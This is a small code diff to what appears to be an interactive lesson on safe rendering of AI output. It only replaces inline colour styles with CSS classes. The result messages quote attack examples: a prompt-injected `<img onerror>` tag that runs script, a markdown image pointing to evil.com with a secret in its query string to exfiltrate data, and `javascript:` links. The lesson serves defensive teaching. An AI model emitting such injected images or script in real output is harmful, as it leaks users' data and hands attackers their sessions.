@@ -218,11 +218,11 @@ console.log("safe link:", safeAiUrl("https://developer.mozilla.org"));`,
       { id: "scheme", label: "URL scheme allowlist? (0=off, 1=https/http/mailto)", min: 0, max: 1, value: 1 }
     ],
     run: v => {
-      if (v.rawHtml) return "<b style='color:#f87171'>XSS CRITICAL!</b> Raw HTML lets prompt-injected <code>&lt;img onerror&gt;</code> execute JS inside your origin!";
-      if (v.extImg) return "<b style='color:#f87171'>DATA EXFILTRATION RISK!</b> Prompt-injected <code>![ok](https://evil.com/?secret=...)</code> steals data with <b>ZERO JS!</b>";
+      if (v.rawHtml) return "<b class='is-bad'>XSS CRITICAL!</b> Raw HTML lets prompt-injected <code>&lt;img onerror&gt;</code> execute JS inside your origin!";
+      if (v.extImg) return "<b class='is-bad'>DATA EXFILTRATION RISK!</b> Prompt-injected <code>![ok](https://evil.com/?secret=...)</code> steals data with <b>ZERO JS!</b>";
       return v.scheme
-        ? "<b style='color:#4ade80'>SAFE AI RENDERER!</b> No raw HTML, external images blocked/allowlisted, URL schemes checked — backstop w/ CSP!"
-        : "<b style='color:#fbbf24'>LINK XSS GAP!</b> Enable <code>https:/http:/mailto:</code> allowlist to block <code>javascript:</code> clicks!";
+        ? "<b class='is-good'>SAFE AI RENDERER!</b> No raw HTML, external images blocked/allowlisted, URL schemes checked — backstop w/ CSP!"
+        : "<b class='is-warn'>LINK XSS GAP!</b> Enable <code>https:/http:/mailto:</code> allowlist to block <code>javascript:</code> clicks!";
     }
   },
   exercises: [
